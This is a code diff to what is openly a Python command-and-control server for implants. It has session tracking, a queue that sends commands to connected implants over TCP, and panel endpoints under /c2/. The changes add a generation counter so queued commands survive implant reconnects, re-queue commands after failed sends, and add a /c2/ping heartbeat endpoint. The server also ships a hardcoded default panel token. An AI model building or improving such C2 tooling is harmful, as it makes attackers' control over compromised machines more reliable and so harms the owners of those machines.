@@ -17,7 +17,7 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from socketserver import StreamRequestHandler, ThreadingTCPServer
 from urllib.parse import parse_qs, unquote, urlparse
 
-VERSION = "2.4.0"
+VERSION = "2.5.0"
 START_TIME = time.time()
 TOKEN = os.environ.get("PANEL_TOKEN", "wta-admin-8443")
 C2_HOST = os.environ.get("C2_HOST", "0.0.0.0")
@@ -42,6 +42,7 @@ class Session:
         self.history = []
         self.tags = []
         self.note = ""
+        self.generation = 0
         self.lock = threading.RLock()
 
     def summary(self):
@@ -119,6 +120,7 @@ def register_session(sid, info, peer, transport="tcp"):
         sess.peer = peer
         sess.transport = transport
         sess.info = info or {}
+        sess.generation += 1
         sess.connected = True
         sess.connected_at = time.time()
         sess.last_seen = time.time()
@@ -196,17 +198,24 @@ class ImplantHandler(StreamRequestHandler):
         sess = register_session(sid, hello.get("info") or {}, self.client_address[0])
 
         stop = threading.Event()
+        generation = sess.generation
 
         def sender():
             while not stop.is_set():
+                if sess.generation != generation:
+                    break
                 try:
                     cmd = sess.pending.get(timeout=0.5)
                 except queue.Empty:
                     continue
+                if sess.generation != generation:
+                    sess.pending.put(cmd)
+                    break
                 try:
                     self.wfile.write((json.dumps(cmd, separators=(",", ":")) + "\n").encode("utf-8"))
                     self.wfile.flush()
                 except Exception:
+                    sess.pending.put(cmd)
                     break
 
         t = threading.Thread(target=sender, daemon=True)
@@ -230,7 +239,8 @@ class ImplantHandler(StreamRequestHandler):
         finally:
             stop.set()
             with state.lock:
-                sess.connected = False
+                if sess.generation == generation:
+                    sess.connected = False
                 sess.last_seen = time.time()
             state.publish("session", {"id": sid, "status": "offline", "ip": sess.peer})
             state.log("session %s disconnected" % sid)
@@ -462,6 +472,15 @@ class PanelHandler(BaseHTTPRequestHandler):
             sid = str(body.get("id") or ("wta-" + uuid.uuid4().hex[:12]))
             register_session(sid, body.get("info") or {}, self.client_address[0], "http")
             return self._send(200, {"ok": True, "id": sid})
+
+        if path == "/c2/ping":
+            sid = q.get("id", [""])[0]
+            with state.lock:
+                sess = state.sessions.get(sid)
+            if sess:
+                sess.connected = True
+                sess.last_seen = time.time()
+            return self._send(200, {"ok": True})
 
         if path == "/c2/result":
             body = self._body()
